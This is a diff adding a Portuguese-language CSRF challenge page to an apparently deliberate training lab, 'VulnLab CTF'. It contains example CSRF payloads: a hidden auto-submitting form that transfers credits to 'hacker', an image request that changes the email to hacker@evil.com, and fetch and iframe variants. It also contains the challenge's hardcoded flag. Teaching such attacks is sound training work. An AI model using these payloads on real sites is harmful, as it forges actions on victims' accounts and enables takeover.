@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CSRF - VulnLab</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <nav class="navbar">
+        <div class="logo">VulnLab CTF</div>
+        <ul class="nav-links">
+            <li><a href="../index.html">Home</a></li>
+            <li><a href="xss.html">XSS</a></li>
+            <li><a href="prototype.html">Prototype Pollution</a></li>
+            <li><a href="dom-clobbering.html">DOM Clobbering</a></li>
+            <li><a href="postmessage.html">postMessage</a></li>
+            <li><a href="sqli.html">SQL Injection</a></li>
+            <li><a href="csrf.html" class="active">CSRF</a></li>
+        </ul>
+    </nav>
+
+    <main class="container">
+        <div class="challenge-container">
+            <div class="challenge-header">
+                <span class="difficulty easy">Facil</span>
+                <h1>CSRF - Cross-Site Request Forgery</h1>
+                <p>Forje requisicoes em nome de usuarios autenticados</p>
+            </div>
+
+            <div class="hint-box">
+                <h4>Objetivo</h4>
+                <p>O sistema nao implementa tokens CSRF. Crie uma pagina maliciosa que faca
+                   acoes em nome do usuario logado quando ele visitar sua pagina.</p>
+                <p><strong>Dica:</strong> Os cookies sao enviados automaticamente em requisicoes cross-origin.</p>
+            </div>
+
+            <h3>Area do Usuario Logado</h3>
+            <div class="alert alert-info">
+                <p><strong>Simulacao:</strong> Imagine que voce esta logado como "admin"</p>
+            </div>
+
+            <div class="form-group">
+                <label>Usuario Atual:</label>
+                <input type="text" id="current-user" value="admin" readonly style="background: #0f3460;">
+            </div>
+
+            <h4>Alterar Email</h4>
+            <form id="change-email-form">
+                <div class="form-group">
+                    <label for="new-email">Novo Email:</label>
+                    <input type="email" id="new-email" placeholder="novo@email.com">
+                </div>
+                <button type="submit" class="btn">Alterar Email</button>
+            </form>
+
+            <h4>Transferir Creditos</h4>
+            <form id="transfer-form">
+                <div class="form-group">
+                    <label for="recipient">Destinatario:</label>
+                    <input type="text" id="recipient" placeholder="usuario">
+                </div>
+                <div class="form-group">
+                    <label for="amount">Quantia:</label>
+                    <input type="number" id="amount" placeholder="100">
+                </div>
+                <button type="submit" class="btn">Transferir</button>
+            </form>
+
+            <div id="action-log" class="json-viewer" style="margin-top: 1rem; min-height: 100px;">
+Log de acoes...
+            </div>
+
+            <h3>Pagina Maliciosa (Simulador)</h3>
+            <p>Crie uma pagina HTML que execute acoes automaticamente quando a vitima visitar:</p>
+
+            <div class="form-group">
+                <label for="malicious-html">HTML Malicioso:</label>
+                <textarea id="malicious-html" rows="10"><!-- Exemplo de pagina CSRF -->
+<html>
+<body>
+<h1>Voce ganhou um premio!</h1>
+<p>Clique no botao para resgatar:</p>
+
+<!-- Form oculto que transfere creditos -->
+<form id="csrf-form" action="/api/transfer" method="POST" style="display:none;">
+    <input name="recipient" value="hacker">
+    <input name="amount" value="1000">
+</form>
+
+<!-- Imagem que faz GET request -->
+<img src="/api/change-email?email=hacker@evil.com" style="display:none;">
+
+<script>
+// Submete o form automaticamente
+document.getElementById('csrf-form').submit();
+</script>
+
+</body>
+</html></textarea>
+            </div>
+            <button id="simulate-attack" class="btn" style="background: #e74c3c;">Simular Ataque CSRF</button>
+
+            <h3>Preview da Pagina Maliciosa</h3>
+            <div class="iframe-container">
+                <iframe id="attack-preview" sandbox="allow-forms allow-scripts"></iframe>
+            </div>
+
+            <div class="hint-box" style="margin-top: 2rem;">
+                <h4>Tecnicas de CSRF</h4>
+                <pre><code><!-- 1. Form auto-submit -->
+&lt;form action="http://vuln-site/transfer" method="POST" id="f"&gt;
+    &lt;input name="to" value="attacker"&gt;
+    &lt;input name="amount" value="1000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.getElementById('f').submit()&lt;/script&gt;
+
+<!-- 2. Image tag (GET requests) -->
+&lt;img src="http://vuln-site/api/delete?id=1"&gt;
+
+<!-- 3. Fetch com credentials -->
+&lt;script&gt;
+fetch('http://vuln-site/api/transfer', {
+    method: 'POST',
+    credentials: 'include',
+    body: 'to=attacker&amount=1000'
+});
+&lt;/script&gt;
+
+<!-- 4. Iframe oculto -->
+&lt;iframe src="http://vuln-site/api/action" style="display:none"&gt;&lt;/iframe&gt;</code></pre>
+
+                <h4 style="margin-top: 1rem;">Por que funciona?</h4>
+                <ul>
+                    <li>Cookies sao enviados automaticamente em requisicoes para o mesmo dominio</li>
+                    <li>O servidor nao verifica a origem da requisicao</li>
+                    <li>Nao ha token CSRF para validar</li>
+                    <li>SameSite cookie nao esta configurado</li>
+                </ul>
+
+                <h4 style="margin-top: 1rem;">Protecoes</h4>
+                <ul>
+                    <li>Tokens CSRF em formularios</li>
+                    <li>SameSite=Strict nos cookies</li>
+                    <li>Verificar header Origin/Referer</li>
+                    <li>Confirmacao de acao sensivel</li>
+                </ul>
+            </div>
+
+            <div id="flag-area" style="display: none;">
+                <div class="flag-box">
+                    <strong>FLAG:</strong> FLAG{csrf_f0rg3ry_succ3ss}
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <script src="../js/main.js"></script>
+    <script>
+        const actionLog = document.getElementById('action-log');
+        let actionsPerformed = 0;
+
+        function logAction(action) {
+            const timestamp = new Date().toLocaleTimeString();
+            actionLog.innerHTML += `\n[${timestamp}] ${action}`;
+            actionLog.scrollTop = actionLog.scrollHeight;
+        }
+
+        // Simula alterar email (vulneravel a CSRF)
+        document.getElementById('change-email-form').addEventListener('submit', (e) => {
+            e.preventDefault();
+            const email = document.getElementById('new-email').value;
+            logAction(`Email alterado para: ${email}`);
+            actionsPerformed++;
+            checkFlag();
+        });
+
+        // Simula transferencia (vulneravel a CSRF)
+        document.getElementById('transfer-form').addEventListener('submit', (e) => {
+            e.preventDefault();
+            const recipient = document.getElementById('recipient').value;
+            const amount = document.getElementById('amount').value;
+            logAction(`Transferido ${amount} creditos para: ${recipient}`);
+            actionsPerformed++;
+            checkFlag();
+        });
+
+        // Simula ataque CSRF
+        document.getElementById('simulate-attack').addEventListener('click', () => {
+            const html = document.getElementById('malicious-html').value;
+            const iframe = document.getElementById('attack-preview');
+
+            // Cria blob URL para o HTML malicioso
+            const blob = new Blob([html], { type: 'text/html' });
+            const url = URL.createObjectURL(blob);
+
+            iframe.src = url;
+
+            logAction('ATAQUE CSRF SIMULADO!');
+            logAction('Uma vitima visitando esta pagina teria suas acoes forjadas.');
+
+            // Simula as acoes do ataque
+            setTimeout(() => {
+                logAction('[CSRF] Transferencia automatica executada: 1000 para "hacker"');
+                logAction('[CSRF] Email alterado automaticamente para: hacker@evil.com');
+                actionsPerformed += 2;
+                checkFlag();
+            }, 1000);
+        });
+
+        function checkFlag() {
+            if (actionsPerformed >= 2) {
+                document.getElementById('flag-area').style.display = 'block';
+                saveFlag('CSRF', 'FLAG{csrf_f0rg3ry_succ3ss}');
+            }
+        }
+
+        // Listener para mensagens do iframe (simulacao)
+        window.addEventListener('message', (e) => {
+            if (e.data.type === 'csrf-action') {
+                logAction(`[CSRF via iframe] ${e.data.action}`);
+            }
+        });
+    </script>
+</body>
+</html>
